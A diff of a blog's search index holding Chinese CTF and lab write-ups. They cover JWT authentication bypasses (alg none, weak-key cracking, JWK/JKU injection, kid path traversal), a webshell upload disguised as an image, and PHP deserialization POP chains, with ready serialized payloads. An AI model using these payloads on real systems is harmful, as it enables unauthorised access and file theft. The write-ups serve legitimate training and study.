@@ -1,6 +1,205 @@
 <?xml version="1.0" encoding="utf-8"?>
 <search>
   <entry>
+    <title>Bp靶场-JWT漏洞</title>
+    <url>/2026/06/06/Burpsuite%E9%9D%B6%E5%9C%BA-JWT%E6%BC%8F%E6%B4%9E%E5%8E%9F%E7%90%86%E6%80%BB%E7%BB%93%E5%8F%8A%E5%A4%8D%E7%8E%B0/</url>
+    <content><![CDATA[一.未验证签名绕过JWT认证靶场地址:实验室：通过未验证签名绕过JWT认证 |网络安全学院
+原理:由于服务器未对jwt签名进行验证,导致任何人生成的jwt都可以通过认证
+靶场复现:准备工具:burpsuite加上jwt editor插件拓展
+目的:伪造用户访问后台/admin,越权删除账户carlos
+1.启动靶场,登录账号密码 wiener:peter,抓取带有自身jwt的数据包进行修改显示401 未授权,需要administrator用户才可以访问/admin
+2.发送到repeater模块,点击Json Web Token直接修改sub的值为administrator
+成功200
+可以来到浏览器替换jwt访问/admin页面点击删除,也可以直接在burpsuit上修改url访问路径/admin/delete?username=carlos删除用户这里我替换好了这里直接删除就好了
+二.通过有缺陷的签名验证实现JWT认证绕过靶场地址:实验：通过有缺陷的签名验证绕过JWT认证 |网络安全学院
+原理:服务器允许签名算法为空,可以将签名算法改成none,从而伪造签名
+复现:1.前面的一系列登录,抓包,操作与上一个一致,只有修改签名使用的算法,改成none即可修改之后由此401变成200,可以重复上一个操作了,将有效jwt复制或者直接接口删除用户
+三.通过弱签名密钥绕过JWT认证靶场地址:实验室：通过弱签名密钥绕过JWT认证 |网络安全学院
+准备工具:jwt_tool工具
+原理:由于签名使用对称加密,并且加密的密钥泄露或者使用的弱密码造成攻击者可以使用该密钥伪造jwt
+复现:
+1.登录,抓包,获取jwt
+2.使用jwt_tool工具进行破解
+字典在题目上给了jwt.secrets.list文件
+python jwt_tool.py &lt;JWT&gt; -C -d jwt.secrets.list
+成功获取了密码
+3.使用jwt.io网站使用密码验证,并且修改验证修改
+将右边的有效jwt复制即可,同上
+四.通过JWK头注入实现JWT认证绕过靶场地址:实验：通过JWK头注入实现JWT认证绕过 |Web Security Academy
+原理:JWK内嵌公钥攻击,就是jwt将公钥放在头部,攻击者通过修改头部控制 JWT 验证所使用的公钥,从而使攻击者变成了签发 JWT 的人.
+JWT header 允许：
+&#123;   &quot;alg&quot;:&quot;RS256&quot;,   &quot;jwk&quot;:&#123;     &quot;kty&quot;:&quot;RSA&quot;,     &quot;n&quot;:&quot;攻击者公钥&quot;,     &quot;e&quot;:&quot;AQAB&quot;   &#125;  &#125;
+
+如果服务器：
+直接使用 header.jwk 验证
+
+攻击者：
+
+用自己私钥签名
+把公钥放 header
+
+服务器验证成功。
+复现:
+1.获取带有自己jwt的/admin包发送到repeater模块,使用jwt editor生成新的rsa key成功生成
+2.在repeater模块,注入自己的rsa公钥
+3.修改用户之后还要点一下sign进行签名
+注意:如果生成过多个key的话,要选择对应的,不要选错了
+4.发送数据,已经变成200,可以访问了,可以直接删除用户了
+五.通过JKU头注入绕过JWT认证靶场地址:实验：通过JKU头注入绕过JWT认证 |网络安全学院
+原理:与上一个类似,上一个是直接使用头部的公钥进行验证,这一个则是头部使用jku字段,加载远程的公钥字段,攻击者只需要搭建一个远程服务器构造特定的返回公钥值,就可以实现绕过认证.
+JWT header 支持字段：
+&#123;  &quot;alg&quot;: &quot;RS256&quot;,  &quot;jku&quot;: &quot;https://attacker.com/jwks.json&quot;,  &quot;kid&quot;: &quot;hack&quot;&#125;
+
+jku &#x3D; JSON Web Key URL含义:指定 JWKS 地址
+JWKS格式:
+&#123;  &quot;keys&quot;:[      &#123;      &quot;kid&quot;:&quot;hack&quot;,      &quot;kty&quot;:&quot;RSA&quot;,      &quot;n&quot;:&quot;攻击者公钥&quot;,      &quot;e&quot;:&quot;AQAB&quot;      &#125;     ]  &#125;
+
+复现:1.同上获取数据包,并且通过jwt editor生成rsa key
+2.复制jwk
+3.去提供的漏洞服务器,构造恶意url
+将刚刚复制的jwk放进以下keys里面,构造有效jwks,并且放到返回中
+&#123;  &quot;keys&quot;:[        ]  &#125;
+
+添加之后
+&#123;  &quot;keys&quot;:[      &#123;        &quot;kty&quot;: &quot;RSA&quot;,        &quot;e&quot;: &quot;AQAB&quot;,        &quot;kid&quot;: &quot;fd9a2045-9d42-4952-919a-93a1e35a56ff&quot;,        &quot;n&quot;: &quot;uKtgYTLgMV3BBvLnLfcn_bSN-tRIbP_1oY7Gu3IxY51hLOSIPKiYeRbiI2fEZBmex6JJ7_YRf9SnQBIc_iyBOXNoZnUUZ5qJzPaI1O2mvmQhnXFHkcuMwneSyxQ1lok1SzeL45AalXwMwANCVqUz83VEziJrNc3fFS0RtoSYzsf3v6uJ82QsMWJ-QTZNhUibvd3BCOIh8aLL-IzFk48fRwcz3CBn0jgtNcx8OG97C6jt04vp0DYhf5ykdLBbzEb9UnM4HKVTrZXdNB2IwYMfPmwfXCoq-5cOLvC7i_mYsPdS6QmQyezTK824nvgKHA-qXO-wysFoQBlVKmJOM3avBQ&quot;    &#125;    ]  &#125;
+
+
+复制恶意url:https://exploit-0a9300cb04f1772a82f3bec4013d000e.exploit-server.net/exploit
+4.回到burpsuite的repeater模块,json web token添加头部字段jku,并且将kid修改成我们刚刚生成的kid,还有administrator
+5.最后sign签名,发包,成功200
+六. 通过kid头路径遍历实现JWT认证绕过靶场地址:实验：通过kid头路径穿越JWT认证 |网络安全学院
+原理:有些代码写成
+key = open(&quot;/keys/&quot; + kid + &quot;.pem&quot;)
+
+通过头部的kid遍历本地的签名文件来作为jwt的签名攻击者可以通过使用../../使服务器读取其他目录的文件,进行签名,然而服务器根目录/dev/null会返回空即可以使用这个来用空来验签,我们用空来签名
+复现:1.一如既往登录将数据包发送到repeater,使用jwt editor 生成symmetric key
+2.将k改成AA==,AA==是空的base64编码
+3.回到repeater模块的json web token,将kid改成../../../../../../../dev/null,跳出到根目录的/dev/null,administrator记得修改
+4.签名jwt,点Sign选择刚刚生成的key,确认
+5.成功200
+]]></content>
+      <tags>
+        <tag>JWT</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>CV Maker[WUSTCTF2020]文件上传漏洞</title>
+    <url>/2026/05/07/CV-Maker-WUSTCTF2020-%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E/</url>
+    <content><![CDATA[进入题目发现并没有文件上传功能，正常注册登录试试
+注册登录后，发现文件上传功能，尝试上传php文件,然后抓包把Content-Type改为图片格式
+上传失败，判断应该是白名单过滤，且对文件内容进行了检测，在文件前加上GIF89a图片头
+上传成功，用图片码也可以，把一个正常图片与php木马文件合成一个木马图片，上传再改文件后缀为.php用蚁剑连接，在目录中找到flag
+]]></content>
+      <tags>
+        <tag>解题wp</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>PHP反序列化POP链 — 利用 [$obj, method] callable 触发 __call</title>
+    <url>/2026/05/21/CTF-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96POP%E9%93%BE%E9%A2%98%E7%9B%AE-DynamicCall-callable%E8%B0%83%E7%94%A8/</url>
+    <content><![CDATA[题目源码&lt;?phperror_reporting(0);class User &#123;    public $profile;    public function __destruct() &#123;        echo $this-&gt;profile;    &#125;&#125;class Profile &#123;    public $name;    public $helper;    public function __toString() &#123;        $this-&gt;helper-&gt;run($this-&gt;name);        return &quot;guest&quot;;    &#125;&#125;class Helper &#123;    public $callback;    public function run($data) &#123;        $fn = $this-&gt;callback;        return $fn($data);    &#125;&#125;class Invoker &#123;    public $target;    public function __invoke($cmd) &#123;        return $this-&gt;target-&gt;execute($cmd);    &#125;&#125;class Executor &#123;    public $handler;    public function execute($cmd) &#123;        return $this-&gt;handler-&gt;process($cmd);    &#125;&#125;class Processor &#123;    public $func;    public function process($cmd) &#123;        $f = $this-&gt;func;        return $f($cmd);    &#125;&#125;class FileReader &#123;    public function read($file) &#123;        return include($file);    &#125;&#125;class DynamicCall &#123;    public $obj;    public function __call($name, $args) &#123;        return $this-&gt;obj-&gt;read($args[0]);    &#125;&#125;if (isset($_POST[&#x27;data&#x27;])) &#123;    $data = $_POST[&#x27;data&#x27;];    unserialize($data);    echo &quot;\nDone&quot;;&#125; else &#123;    highlight_file(__FILE__);&#125;?&gt;
+
+入口点：unserialize($_POST[&#39;data&#39;])
+
+
+魔术方法分析
+
+
+魔术方法
+所在类
+触发条件
+
+
+
+__destruct()
+User
+对象被销毁时
+
+
+__toString()
+Profile
+对象被当作字符串时（echo）
+
+
+__invoke()
+Invoker
+对象被当作函数调用时
+
+
+__call()
+DynamicCall
+调用对象上不存在的方法时
+
+
+POP链构造思路Step 1: 起点 — __destructclass User &#123;    public $profile;    public function __destruct() &#123;        echo $this-&gt;profile;  // profile 是 Profile 对象 → 触发 __toString    &#125;&#125;
+
+unserialize() 结束后，$user 对象被销毁，触发 __destruct()。其中 echo $this-&gt;profile 把 profile 属性当字符串输出，如果 profile 是一个 Profile 对象，则触发它的 __toString()。
+Step 2: __toString → 调用 helper-&gt;run()class Profile &#123;    public $name;    public $helper;    public function __toString() &#123;        $this-&gt;helper-&gt;run($this-&gt;name);  // helper = Helper 对象        return &quot;guest&quot;;    &#125;&#125;
+
+Profile::__toString() 调用 $this-&gt;helper-&gt;run($this-&gt;name)，这里 helper 是一个 Helper 对象，name 是要读取的文件路径。
+Step 3: Helper::run → 回调函数调用 → __invokeclass Helper &#123;    public $callback;    public function run($data) &#123;        $fn = $this-&gt;callback;  // callback = Invoker 对象        return $fn($data);      // 把对象当函数调用 → 触发 __invoke    &#125;&#125;
+
+Helper::run() 取出 $this-&gt;callback 赋值给 $fn，然后 $fn($data) 把 $fn 当作函数调用。如果 $fn 是一个 Invoker 对象，则触发 Invoker::__invoke($data)。
+这里传入的 $data 就是文件路径字符串。
+Step 4: __invoke → 调用 target-&gt;execute()class Invoker &#123;    public $target;    public function __invoke($cmd) &#123;        return $this-&gt;target-&gt;execute($cmd);  // target = Executor 对象    &#125;&#125;
+
+Invoker::__invoke($cmd) 调用 $this-&gt;target-&gt;execute($cmd)，target 是一个 Executor 对象。
+Step 5: Executor::execute → 调用 handler-&gt;process()class Executor &#123;    public $handler;    public function execute($cmd) &#123;        return $this-&gt;handler-&gt;process($cmd);  // handler = Processor 对象    &#125;&#125;
+
+Executor::execute($cmd) 调用 $this-&gt;handler-&gt;process($cmd)，handler 是一个 Processor 对象。
+Step 6: Processor::process → callable 数组 → __callclass Processor &#123;    public $func;    public function process($cmd) &#123;        $f = $this-&gt;func;      // func = [DynamicCall对象, &#x27;p&#x27;]        return $f($cmd);       // 触发 DynamicCall::__call(&#x27;p&#x27;, [$cmd])    &#125;&#125;
+
+关键点来了： $this-&gt;func 被设为 [$d, &#39;p&#39;]，这是一个 PHP callable 数组。$f($cmd) 等价于调用 $d-&gt;p($cmd)。
+由于 DynamicCall 类没有 p() 这个方法，PHP 会触发 __call(&#39;p&#39;, [$cmd])。
+Step 7: __call → 调用 obj-&gt;read() → 文件包含class DynamicCall &#123;    public $obj;    public function __call($name, $args) &#123;        return $this-&gt;obj-&gt;read($args[0]);  // obj = FileReader, $args[0] = 文件路径    &#125;&#125;class FileReader &#123;    public function read($file) &#123;        return include($file);  // PHP伪协议读取文件    &#125;&#125;
+
+__call($name, $args) 中：
+
+$name &#x3D; &#39;p&#39;（调用的方法名，这里不重要）
+$args[0] &#x3D; 文件路径字符串（从 Profile::$name 一路传过来的）
+
+$this-&gt;obj 是 FileReader 对象，所以调用 FileReader::read($args[0]) → include($file)，完成文件包含。
+完整的POP链User::__destruct()  → echo $this-&gt;profile    → Profile::__toString()      → $this-&gt;helper-&gt;run($this-&gt;name)        → Helper::run()          → $fn = $this-&gt;callback; $fn($data)        // $fn 是 Invoker，触发 __invoke            → Invoker::__invoke($cmd)              → $this-&gt;target-&gt;execute($cmd)          // target 是 Executor                → Executor::execute($cmd)                  → $this-&gt;handler-&gt;process($cmd)     // handler 是 Processor                    → Processor::process($cmd)                      → $f = $this-&gt;func; $f($cmd)    // $f = [$d, &#x27;p&#x27;]，触发 __call                        → DynamicCall::__call(&#x27;p&#x27;, [$cmd])                          → $this-&gt;obj-&gt;read($args[0]) // obj 是 FileReader                            → FileReader::read($file)                              → include($file)         // 文件包含！
+
+关键技巧：PHP Callable 数组触发 __callPHP 中，[$object, &#39;methodName&#39;] 是一个合法的 callable 类型。当你执行：
+$obj = new DynamicCall();$callback = [$obj, &#x27;hello&#x27;];$callback(&#x27;world&#x27;);
+
+PHP 会尝试调用 $obj-&gt;hello(&#39;world&#39;)，如果 hello() 方法不存在，就会触发：
+public function __call($name, $args) &#123;    // $name = &#x27;hello&#x27;    // $args = [&#x27;world&#x27;]&#125;
+
+这个特性是这条 POP 链能够将 Processor 连接到 DynamicCall 的关键。Processor::process() 中的 $f($cmd) 可以是任何 callable，包括 [$obj, &#39;method&#39;] 这种形式。
+构造 Payload$d = new DynamicCall();$d-&gt;obj = new FileReader();$process = new Processor();$process-&gt;func = [$d, &#x27;p&#x27;];   // callable 数组，最终触发 __call$executor = new Executor();$executor-&gt;handler = $process;$invoker = new Invoker();$invoker-&gt;target = $executor;$helper = new Helper();$helper-&gt;callback = $invoker;$profile = new Profile();$profile-&gt;helper = $helper;$profile-&gt;name = &#x27;php://filter/convert.base64-encode/resource=flag.php&#x27;;$user = new User();$user-&gt;profile = $profile;echo serialize($user);
+
+输出序列化数据：
+O:4:&quot;User&quot;:1:&#123;s:7:&quot;profile&quot;;O:7:&quot;Profile&quot;:2:&#123;s:4:&quot;name&quot;;s:52:&quot;php://filter/convert.base64-encode/resource=flag.php&quot;;s:6:&quot;helper&quot;;O:6:&quot;Helper&quot;:1:&#123;s:8:&quot;callback&quot;;O:7:&quot;Invoker&quot;:1:&#123;s:6:&quot;target&quot;;O:8:&quot;Executor&quot;:1:&#123;s:7:&quot;handler&quot;;O:9:&quot;Processor&quot;:1:&#123;s:4:&quot;func&quot;;a:2:&#123;i:0;O:11:&quot;DynamicCall&quot;:1:&#123;s:3:&quot;obj&quot;;O:10:&quot;FileReader&quot;:0:&#123;&#125;&#125;i:1;s:1:&quot;p&quot;;&#125;&#125;&#125;&#125;&#125;&#125;&#125;#最好url编码
+
+发post请求：
+data=O:4:&quot;User&quot;:1:&#123;s:7:&quot;profile&quot;;O:7:&quot;Profile&quot;:2:&#123;s:4:&quot;name&quot;;s:52:&quot;php://filter/convert.base64-encode/resource=flag.php&quot;;s:6:&quot;helper&quot;;O:6:&quot;Helper&quot;:1:&#123;s:8:&quot;callback&quot;;O:7:&quot;Invoker&quot;:1:&#123;s:6:&quot;target&quot;;O:8:&quot;Executor&quot;:1:&#123;s:7:&quot;handler&quot;;O:9:&quot;Processor&quot;:1:&#123;s:4:&quot;func&quot;;a:2:&#123;i:0;O:11:&quot;DynamicCall&quot;:1:&#123;s:3:&quot;obj&quot;;O:10:&quot;FileReader&quot;:0:&#123;&#125;&#125;i:1;s:1:&quot;p&quot;;&#125;&#125;&#125;&#125;&#125;&#125;&#125;
+
+获取 Flag返回文件文本的base64编码：
+
+PD9waHAKZWNobyAi5L2g5Zyo5bmy5LuA5LmIIjsKJGZsYWc9ImZsYWd7dHFsdHFsdHFsfSI7Cg&#x3D;&#x3D;
+
+Base64 解码得到 flag.php 源码：
+&lt;?phpecho &quot;你在干嘛呀&quot;;$flag=&quot;flag&#123;tqltqltql&#125;&quot;;
+
+Flag: flag{tqltqltql}
+总结这道题考察了以下知识点：
+
+反序列化POP链 — 串联多个魔术方法构造利用链
+[$obj, &#39;method&#39;] Callable 用法 — PHP 中数组形式的 callable 可以路由到 __call()，这是连接 Processor → DynamicCall 的关键
+__call() 魔术方法 — 当调用不存在的方法时触发，接收方法名和参数数组
+__invoke() 魔术方法 — 当对象被当作函数调用时触发
+PHP伪协议 — php://filter/convert.base64-encode/resource= 读取 PHP 文件源码（避免 PHP 代码被执行导致看不到输出）
+include() 文件包含 — 利用 PHP 流包装器实现任意文件读取
+
+]]></content>
+      <tags>
+        <tag>解题wp</tag>
+        <tag>反序列化</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>[ASIS 2019]Unicorn Shop — Unicode编码绕过</title>
     <url>/2026/06/10/ASIS-2019-Unicorn-Shop-Unicode%E6%95%B0%E5%AD%97%E5%B1%9E%E6%80%A7%E7%BB%95%E8%BF%87/</url>
     <content><![CDATA[题目描述进入题目是一个独角兽商店（Unicorn Shop），有四种独角兽商品：
@@ -329,123 +528,6 @@ DeepSeek-V4-Claude-Code-MCP
       </tags>
   </entry>
   <entry>
-    <title>CV Maker[WUSTCTF2020]文件上传漏洞</title>
-    <url>/2026/05/07/CV-Maker-WUSTCTF2020-%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E/</url>
-    <content><![CDATA[进入题目发现并没有文件上传功能，正常注册登录试试
-注册登录后，发现文件上传功能，尝试上传php文件,然后抓包把Content-Type改为图片格式
-上传失败，判断应该是白名单过滤，且对文件内容进行了检测，在文件前加上GIF89a图片头
-上传成功，用图片码也可以，把一个正常图片与php木马文件合成一个木马图片，上传再改文件后缀为.php用蚁剑连接，在目录中找到flag
-]]></content>
-      <tags>
-        <tag>解题wp</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>PHP反序列化POP链 — 利用 [$obj, method] callable 触发 __call</title>
-    <url>/2026/05/21/CTF-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96POP%E9%93%BE%E9%A2%98%E7%9B%AE-DynamicCall-callable%E8%B0%83%E7%94%A8/</url>
-    <content><![CDATA[题目源码&lt;?phperror_reporting(0);class User &#123;    public $profile;    public function __destruct() &#123;        echo $this-&gt;profile;    &#125;&#125;class Profile &#123;    public $name;    public $helper;    public function __toString() &#123;        $this-&gt;helper-&gt;run($this-&gt;name);        return &quot;guest&quot;;    &#125;&#125;class Helper &#123;    public $callback;    public function run($data) &#123;        $fn = $this-&gt;callback;        return $fn($data);    &#125;&#125;class Invoker &#123;    public $target;    public function __invoke($cmd) &#123;        return $this-&gt;target-&gt;execute($cmd);    &#125;&#125;class Executor &#123;    public $handler;    public function execute($cmd) &#123;        return $this-&gt;handler-&gt;process($cmd);    &#125;&#125;class Processor &#123;    public $func;    public function process($cmd) &#123;        $f = $this-&gt;func;        return $f($cmd);    &#125;&#125;class FileReader &#123;    public function read($file) &#123;        return include($file);    &#125;&#125;class DynamicCall &#123;    public $obj;    public function __call($name, $args) &#123;        return $this-&gt;obj-&gt;read($args[0]);    &#125;&#125;if (isset($_POST[&#x27;data&#x27;])) &#123;    $data = $_POST[&#x27;data&#x27;];    unserialize($data);    echo &quot;\nDone&quot;;&#125; else &#123;    highlight_file(__FILE__);&#125;?&gt;
-
-入口点：unserialize($_POST[&#39;data&#39;])
-
-
-魔术方法分析
-
-
-魔术方法
-所在类
-触发条件
-
-
-
-__destruct()
-User
-对象被销毁时
-
-
-__toString()
-Profile
-对象被当作字符串时（echo）
-
-
-__invoke()
-Invoker
-对象被当作函数调用时
-
-
-__call()
-DynamicCall
-调用对象上不存在的方法时
-
-
-POP链构造思路Step 1: 起点 — __destructclass User &#123;    public $profile;    public function __destruct() &#123;        echo $this-&gt;profile;  // profile 是 Profile 对象 → 触发 __toString    &#125;&#125;
-
-unserialize() 结束后，$user 对象被销毁，触发 __destruct()。其中 echo $this-&gt;profile 把 profile 属性当字符串输出，如果 profile 是一个 Profile 对象，则触发它的 __toString()。
-Step 2: __toString → 调用 helper-&gt;run()class Profile &#123;    public $name;    public $helper;    public function __toString() &#123;        $this-&gt;helper-&gt;run($this-&gt;name);  // helper = Helper 对象        return &quot;guest&quot;;    &#125;&#125;
-
-Profile::__toString() 调用 $this-&gt;helper-&gt;run($this-&gt;name)，这里 helper 是一个 Helper 对象，name 是要读取的文件路径。
-Step 3: Helper::run → 回调函数调用 → __invokeclass Helper &#123;    public $callback;    public function run($data) &#123;        $fn = $this-&gt;callback;  // callback = Invoker 对象        return $fn($data);      // 把对象当函数调用 → 触发 __invoke    &#125;&#125;
-
-Helper::run() 取出 $this-&gt;callback 赋值给 $fn，然后 $fn($data) 把 $fn 当作函数调用。如果 $fn 是一个 Invoker 对象，则触发 Invoker::__invoke($data)。
-这里传入的 $data 就是文件路径字符串。
-Step 4: __invoke → 调用 target-&gt;execute()class Invoker &#123;    public $target;    public function __invoke($cmd) &#123;        return $this-&gt;target-&gt;execute($cmd);  // target = Executor 对象    &#125;&#125;
-
-Invoker::__invoke($cmd) 调用 $this-&gt;target-&gt;execute($cmd)，target 是一个 Executor 对象。
-Step 5: Executor::execute → 调用 handler-&gt;process()class Executor &#123;    public $handler;    public function execute($cmd) &#123;        return $this-&gt;handler-&gt;process($cmd);  // handler = Processor 对象    &#125;&#125;
-
-Executor::execute($cmd) 调用 $this-&gt;handler-&gt;process($cmd)，handler 是一个 Processor 对象。
-Step 6: Processor::process → callable 数组 → __callclass Processor &#123;    public $func;    public function process($cmd) &#123;        $f = $this-&gt;func;      // func = [DynamicCall对象, &#x27;p&#x27;]        return $f($cmd);       // 触发 DynamicCall::__call(&#x27;p&#x27;, [$cmd])    &#125;&#125;
-
-关键点来了： $this-&gt;func 被设为 [$d, &#39;p&#39;]，这是一个 PHP callable 数组。$f($cmd) 等价于调用 $d-&gt;p($cmd)。
-由于 DynamicCall 类没有 p() 这个方法，PHP 会触发 __call(&#39;p&#39;, [$cmd])。
-Step 7: __call → 调用 obj-&gt;read() → 文件包含class DynamicCall &#123;    public $obj;    public function __call($name, $args) &#123;        return $this-&gt;obj-&gt;read($args[0]);  // obj = FileReader, $args[0] = 文件路径    &#125;&#125;class FileReader &#123;    public function read($file) &#123;        return include($file);  // PHP伪协议读取文件    &#125;&#125;
-
-__call($name, $args) 中：
-
-$name &#x3D; &#39;p&#39;（调用的方法名，这里不重要）
-$args[0] &#x3D; 文件路径字符串（从 Profile::$name 一路传过来的）
-
-$this-&gt;obj 是 FileReader 对象，所以调用 FileReader::read($args[0]) → include($file)，完成文件包含。
-完整的POP链User::__destruct()  → echo $this-&gt;profile    → Profile::__toString()      → $this-&gt;helper-&gt;run($this-&gt;name)        → Helper::run()          → $fn = $this-&gt;callback; $fn($data)        // $fn 是 Invoker，触发 __invoke            → Invoker::__invoke($cmd)              → $this-&gt;target-&gt;execute($cmd)          // target 是 Executor                → Executor::execute($cmd)                  → $this-&gt;handler-&gt;process($cmd)     // handler 是 Processor                    → Processor::process($cmd)                      → $f = $this-&gt;func; $f($cmd)    // $f = [$d, &#x27;p&#x27;]，触发 __call                        → DynamicCall::__call(&#x27;p&#x27;, [$cmd])                          → $this-&gt;obj-&gt;read($args[0]) // obj 是 FileReader                            → FileReader::read($file)                              → include($file)         // 文件包含！
-
-关键技巧：PHP Callable 数组触发 __callPHP 中，[$object, &#39;methodName&#39;] 是一个合法的 callable 类型。当你执行：
-$obj = new DynamicCall();$callback = [$obj, &#x27;hello&#x27;];$callback(&#x27;world&#x27;);
-
-PHP 会尝试调用 $obj-&gt;hello(&#39;world&#39;)，如果 hello() 方法不存在，就会触发：
-public function __call($name, $args) &#123;    // $name = &#x27;hello&#x27;    // $args = [&#x27;world&#x27;]&#125;
-
-这个特性是这条 POP 链能够将 Processor 连接到 DynamicCall 的关键。Processor::process() 中的 $f($cmd) 可以是任何 callable，包括 [$obj, &#39;method&#39;] 这种形式。
-构造 Payload$d = new DynamicCall();$d-&gt;obj = new FileReader();$process = new Processor();$process-&gt;func = [$d, &#x27;p&#x27;];   // callable 数组，最终触发 __call$executor = new Executor();$executor-&gt;handler = $process;$invoker = new Invoker();$invoker-&gt;target = $executor;$helper = new Helper();$helper-&gt;callback = $invoker;$profile = new Profile();$profile-&gt;helper = $helper;$profile-&gt;name = &#x27;php://filter/convert.base64-encode/resource=flag.php&#x27;;$user = new User();$user-&gt;profile = $profile;echo serialize($user);
-
-输出序列化数据：
-O:4:&quot;User&quot;:1:&#123;s:7:&quot;profile&quot;;O:7:&quot;Profile&quot;:2:&#123;s:4:&quot;name&quot;;s:52:&quot;php://filter/convert.base64-encode/resource=flag.php&quot;;s:6:&quot;helper&quot;;O:6:&quot;Helper&quot;:1:&#123;s:8:&quot;callback&quot;;O:7:&quot;Invoker&quot;:1:&#123;s:6:&quot;target&quot;;O:8:&quot;Executor&quot;:1:&#123;s:7:&quot;handler&quot;;O:9:&quot;Processor&quot;:1:&#123;s:4:&quot;func&quot;;a:2:&#123;i:0;O:11:&quot;DynamicCall&quot;:1:&#123;s:3:&quot;obj&quot;;O:10:&quot;FileReader&quot;:0:&#123;&#125;&#125;i:1;s:1:&quot;p&quot;;&#125;&#125;&#125;&#125;&#125;&#125;&#125;#最好url编码
-
-发post请求：
-data=O:4:&quot;User&quot;:1:&#123;s:7:&quot;profile&quot;;O:7:&quot;Profile&quot;:2:&#123;s:4:&quot;name&quot;;s:52:&quot;php://filter/convert.base64-encode/resource=flag.php&quot;;s:6:&quot;helper&quot;;O:6:&quot;Helper&quot;:1:&#123;s:8:&quot;callback&quot;;O:7:&quot;Invoker&quot;:1:&#123;s:6:&quot;target&quot;;O:8:&quot;Executor&quot;:1:&#123;s:7:&quot;handler&quot;;O:9:&quot;Processor&quot;:1:&#123;s:4:&quot;func&quot;;a:2:&#123;i:0;O:11:&quot;DynamicCall&quot;:1:&#123;s:3:&quot;obj&quot;;O:10:&quot;FileReader&quot;:0:&#123;&#125;&#125;i:1;s:1:&quot;p&quot;;&#125;&#125;&#125;&#125;&#125;&#125;&#125;
-
-获取 Flag返回文件文本的base64编码：
-
-PD9waHAKZWNobyAi5L2g5Zyo5bmy5LuA5LmIIjsKJGZsYWc9ImZsYWd7dHFsdHFsdHFsfSI7Cg&#x3D;&#x3D;
-
-Base64 解码得到 flag.php 源码：
-&lt;?phpecho &quot;你在干嘛呀&quot;;$flag=&quot;flag&#123;tqltqltql&#125;&quot;;
-
-Flag: flag{tqltqltql}
-总结这道题考察了以下知识点：
-
-反序列化POP链 — 串联多个魔术方法构造利用链
-[$obj, &#39;method&#39;] Callable 用法 — PHP 中数组形式的 callable 可以路由到 __call()，这是连接 Processor → DynamicCall 的关键
-__call() 魔术方法 — 当调用不存在的方法时触发，接收方法名和参数数组
-__invoke() 魔术方法 — 当对象被当作函数调用时触发
-PHP伪协议 — php://filter/convert.base64-encode/resource= 读取 PHP 文件源码（避免 PHP 代码被执行导致看不到输出）
-include() 文件包含 — 利用 PHP 流包装器实现任意文件读取
-
-]]></content>
-      <tags>
-        <tag>解题wp</tag>
-        <tag>反序列化</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>[BJDCTF2020]Cookie is so stable(cookie+Twig模板注入)</title>
     <url>/2026/06/17/DASCTF-Cookie-SSTI%E6%B3%A8%E5%85%A5(BJDCTF2020-Cookie-is-so-stable)/</url>
     <content><![CDATA[题目描述题目地址：http://ctf2.dasctf.com
@@ -508,6 +590,118 @@ setLoader 原本用于设置模板加载器，这里被替换为了命令执行�
       </tags>
   </entry>
   <entry>
+    <title>[MRCTF2020]Ezpop,构造反序列化pop链</title>
+    <url>/2026/05/13/MRCTF2020-Ezpop-%E6%9E%84%E9%80%A0%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96pop%E9%93%BE/</url>
+    <content><![CDATA[拿到题目后先解析代码class Modifier &#123;    protected  $var;    public function append($value)&#123;        include($value);    &#125;    public function __invoke()&#123;        $this-&gt;append($this-&gt;var);    &#125;&#125;class Show&#123;    public $source;    public $str;    public function __construct($file=&#x27;index.php&#x27;)&#123;        $this-&gt;source = $file;        echo &#x27;Welcome to &#x27;.$this-&gt;source.&quot;&lt;br&gt;&quot;;    &#125;    public function __toString()&#123;        return $this-&gt;str-&gt;source;    &#125;    public function __wakeup()&#123;        if(preg_match(&quot;/gopher|http|file|ftp|https|dict|\.\./i&quot;, $this-&gt;source)) &#123;            echo &quot;hacker&quot;;            $this-&gt;source = &quot;index.php&quot;;        &#125;    &#125;&#125;class Test&#123;    public $p;    public function __construct()&#123;        $this-&gt;p = array();    &#125;    public function __get($key)&#123;        $function = $this-&gt;p;        return $function();    &#125;&#125;if(isset($_GET[&#x27;pop&#x27;]))&#123;    @unserialize($_GET[&#x27;pop&#x27;]);&#125;else&#123;    $a=new Show;    highlight_file(__FILE__);&#125;
+从代码中可以看出
+Modifier类是一个过滤器类，用于过滤输入的文件路径
+Show类是一个显示类，用于显示文件内容
+Test类是一个测试类，用于测试Modifier类的过滤功能
+__wakeup方法用于在反序列化时检查文件路径是否包含特殊字符，如有则过滤
+
+构造pop链1. 发现Modifier类中有include函数,可以作为突破口，把flag.php包含进来查看flag，但是有__invoke方法，所以只有它被当成函数执行的时候才会执行2. 又发现Test类中有__get方法，它把$p变量当成了函数执行，所以可以把$p变量的值设置为Modifier类的实例，这样就可以在__get方法中调用Modifier类的__invoke方法，从而包含flag.php文件，但是只有调用不存在或无法访问的属性时才会调用__get方法3. 发现Show类中__toString方法，它调用了$str变量的source属性，可以把$str变量的值设置为Test类的实例，因为Test中没有source属性，所以这样就可以在__toString方法中调用Test类的__get方法，但是只有它被当成字符串执行时才会调用__toString方法4. 而Show中的construct方法把source属性当成了字符串执行，所以可以把source属性的值设置为Show类的实例，这样就可以在__construct方法中调用Show类的__toString方法，从而包含flag.php文件执行pop链把Modifier类的var属性设置为flag.php,然后各种赋值，最后序列化class Modifier&#123;    protected  $var = &#x27;flag.php&#x27;;    public function append($value)    &#123;        include($value);    &#125;    public function __invoke()    &#123;        $this-&gt;append($this-&gt;var);    &#125;&#125;
+$a = new Modifier;$b = new Show();$c = new Test;$c-&gt;p = $a;$b-&gt;str = $c;$b-&gt;source = $b;echo serialize($b);
+得到序列化字符串
